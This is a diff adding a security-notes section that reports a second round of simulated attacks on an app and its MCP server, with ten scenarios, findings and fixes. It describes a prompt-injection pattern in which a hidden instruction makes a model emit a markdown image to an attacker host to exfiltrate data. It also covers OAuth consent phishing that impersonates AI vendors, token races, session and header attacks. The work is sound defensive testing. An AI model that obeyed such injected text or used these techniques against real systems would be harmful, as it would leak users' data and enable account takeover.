@@ -406,3 +406,37 @@ precedence.
 CodeQL on the PR flagged three items:
 - **Modulo bias in recovery-code generation** (31-letter alphabet). Fixed: `crypto.randomInt`.
 - **`page-gate.ts` and `mcp/share-confirm.ts` "password hash with insufficient effort"**: false positives. Both are HMAC-SHA256 signatures over a bcrypt hash or a user id, not password storage. They should be dismissed as such in GitHub code scanning.
+
+## Attack simulation, round 2: 2026 vibe-code attack patterns (2026-12-03)
+
+Research first (public write-ups from Q3–Q4 2026 on attacks against
+AI-built apps and MCP servers), then ten scenarios built from it, run the
+same way as round 1: local production build, throwaway database, fake
+tenants, nothing live touched.
+
+Patterns researched: one-click account takeover through MCP OAuth dynamic
+client registration (most MCP servers accept any client name and redirect);
+data exfiltration through markdown images in assistant output (a hidden
+instruction makes the model emit `![](https://attacker/?d=…)`, which the
+chat client fetches); the October/November 2026 Next.js advisories (image
+optimizer, cache poisoning, middleware/header tricks); secrets and source
+maps in client bundles; race conditions on limits and single-use tokens;
+credentials that survive a password reset; JWT sessions that survive
+sign-out; account enumeration; webhook and cron forgery.
+
+| # | Attack | Result |
+|---|---|---|
+| B1 | OAuth consent phishing: register a client called "Claude" with an attacker redirect, send the victim the consent link | **Found:** the screen showed the redirect host but had no "unverified app" warning and used the self-declared name. **Fixed:** registration refuses Claude / Anthropic / ChatGPT / OpenAI / Dealbeam names unless every redirect is on that vendor's host or a local app (`impersonatesKnownApp`); the consent screen names the app after its redirect host (`presentClient`: claude.ai, chatgpt.com are "Verified"), and any other web host gets a warning. Code replay, `plain` PKCE and unregistered redirects were already refused |
+| B2 | Persistence: mint an API key from a stolen session, survive the owner's password change | **Found:** the key kept working (password reset revoked OAuth but not keys; password change revoked neither). **Fixed:** password change, reset and admin reset revoke every API key and OAuth grant (`lib/credential-revocation.ts`); a new API key emails the owner |
+| B3 | Next.js header tricks: `x-middleware-subrequest`, RSC prefetch, image-optimizer SSRF, `x-forwarded-host` on redirects | **Found:** the `?ref=` redirect built its Location from `x-forwarded-host`, with no cache header (open redirect / cache poisoning when not behind Vercel). **Fixed:** middleware reads that header only on Vercel (where the edge overwrites it) and marks redirects `no-store`. The rest was blocked |
+| B4 | Secrets and source maps in `.next/static` | Blocked (no server env values, no `.map` files) |
+| B5 | Races: 12 parallel page / deal creates on FREE, one recovery code ×8, one `share_page` confirm token ×5 | **Found:** the confirm token was reusable (two sends). **Fixed:** the token is spent on first use (`lib/single-use.ts`, the nonce table), so a replay or race sends nothing. Plan caps and recovery codes held |
+| B6 | Render DoS: 60 000-deep nested document, 30 MB body | Blocked (rendered in 56 ms; 400) |
+| B7 | Markdown-image exfiltration through visitor text (CTA label, link text, gate name) reaching `get_recent_activity` / `list_contacts` | **Found:** markdown images, links and raw `<img>` reached the assistant intact; also, a buyer session could be started on an email-gated page without passing the gate. **Fixed:** `untrustedText` defangs markup (`![` → `[`, `](` / `][` / `]:` broken, `<>` removed) and `list_contacts` / `list_companies` use it; `POST /api/buyer/session` requires the page's gates (`passesBuyerGates`) |
+| B8 | Account enumeration: signup, forgot password, sign-in timing | **Found:** signup answered 409 "already exists". **Fixed:** signup answers `201 {ok:true}` either way (hash computed on both paths) and emails the existing owner (one per hour). Residual: the client's automatic sign-in after signup only succeeds for a new account, an oracle limited by the signup limiter (3/min per IP). Forgot password and sign-in timing were already uniform |
+| B9 | Sessions: forged and `alg:none` JWTs, stolen cookie after the victim signs out, cross-site `text/plain` POST, CORS | **Found:** a copied cookie stayed valid after sign-out. **Fixed:** each sign-in gets a session id (`sid`); sign-out records it (Auth.js `events.signOut`) and the 5-minute recheck refuses it, so a copied cookie dies within `SESSION_RECHECK_MS`. The rest was blocked |
+| B10 | Stripe webhook unsigned / wrong secret / replayed, cron near-miss secret or secret in query, API key in query or cookie, revoked key | Blocked (400 / 401) |
+
+All fixes were re-run against a fresh build with the same scripts and came
+back blocked. Pinned by `src/lib/__tests__/vibe-attacks-round2.test.ts`,
+`untrusted.test.ts` and the replay case in `mcp-server.test.ts`.
